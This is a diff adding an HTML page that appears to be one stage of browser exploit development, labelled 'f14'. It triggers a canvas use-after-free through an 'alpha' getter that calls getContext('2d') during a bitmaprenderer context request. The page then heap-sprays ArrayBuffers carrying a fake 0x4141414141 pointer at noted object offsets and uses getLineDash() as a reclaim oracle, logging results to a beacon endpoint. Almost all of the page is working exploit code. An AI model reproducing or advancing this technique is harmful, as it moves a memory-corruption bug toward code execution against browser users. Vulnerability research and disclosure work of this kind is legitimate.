@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>f14 — AB-reclaim discriminator, alpha family, lineDash-only read</title>
+<style>
+  html, body { margin: 0; background: #0b0f14; color: #c8e6c9; font: 13px/1.5 ui-monospace, Menlo, Consolas, monospace; }
+  #wrap { padding: 12px; }
+  button { font: inherit; padding: 10px 22px; background: #063; color: #cfc; border: 1px solid #0a6; border-radius: 6px; }
+  pre { white-space: pre-wrap; word-break: break-word; }
+</style>
+</head>
+<body>
+<div id="wrap">
+  <h2>f14 — AB(768) reclaim discriminator in the alpha/bitmaprenderer family</h2>
+  <p>f12/f13 failed because the desync family's dangling state is hard-dead
+     without reclaim (null ptrs → SEGV on any read, baseline included). This
+     family's baseline is soft (stale-but-mapped dash reads, x1423-12). Reads
+     touch ONLY the lineDash Vector deref (@+168, cap @+176, size @+180) — the
+     stateStack (@+112) is never touched, so null-stack crashes cannot confound.
+     <b>N</b>: trigger, no spray → stale floats expected.
+     <b>M</b>: trigger + 200×AB(768) with +168=0x4141414141, cap=1, size=1 →
+     SEGV iff AB reclaim placed our bytes; stale floats = reclaim inert on 14.23.</p>
+  <button id="run" type="button">RUN f14 (arm from ?arm=, default N)</button>
+  <pre id="out">idle</pre>
+</div>
+<script>
+'use strict';
+var out = document.getElementById('out');
+function B(s) {
+  try { new Image().src = '/beacon/F14-' + encodeURIComponent(String(s).slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+  out.textContent += s + '\n';
+}
+function setU64(dv, off, lo, hi) { dv.setUint32(off, lo, true); dv.setUint32(off + 4, hi, true); }
+function run() {
+  out.textContent = '';
+  var m = /[?&]arm=([NM])/.exec(location.search);
+  var arm = m ? m[1] : 'N';
+  B('F14-START arm=' + arm);
+
+  /* ---- trigger: alpha-getter / bitmaprenderer spelling (f3 / x1423-09 harness) ---- */
+  var canvas = document.createElement('canvas');
+  canvas.width = 1; canvas.height = 1;
+  document.body.appendChild(canvas);
+  var inner = null;
+  var settings = {};
+  Object.defineProperty(settings, 'alpha', {
+    get: function () {
+      inner = canvas.getContext('2d');
+      return true;
+    }
+  });
+  var outer = null;
+  try { outer = canvas.getContext('bitmaprenderer', settings); } catch (e) { outer = null; }
+  if (!inner || outer === inner) { B('F14-NO-UAF ' + JSON.stringify({ inner: !!inner })); return; }
+  B('F14-UAF ok');
+
+  /* ---- reclaim phase ---- */
+  if (arm === 'M') {
+    for (var f = 0; f < 600; f++) new ArrayBuffer(16);
+    var abs = [];
+    for (var i = 0; i < 200; i++) {
+      var ab = new ArrayBuffer(768);
+      var dv = new DataView(ab);
+      setU64(dv, 168, 0x41414141, 0x00000041);
+      dv.setUint32(176, 1, true);
+      dv.setUint32(180, 1, true);
+      abs.push(ab);
+    }
+    B('F14-SPRAY ' + abs.length);
+  } else {
+    B('F14-SPRAY 0 (baseline)');
+  }
+
+  /* ---- the oracle read: lineDash Vector deref ONLY ---- */
+  var dash = null, err = null;
+  try { dash = inner.getLineDash(); } catch (e) { err = String(e).slice(0, 120); }
+  B('F14-RESULT arm=' + arm + ' ' + JSON.stringify({
+    dash: dash ? dash.slice(0, 4) : null, err: err
+  }));
+  B('F14-DONE arm=' + arm);
+}
+document.getElementById('run').addEventListener('click', run);
+B('F14-READY arm-default=N');
+</script>
+</body>
+</html>
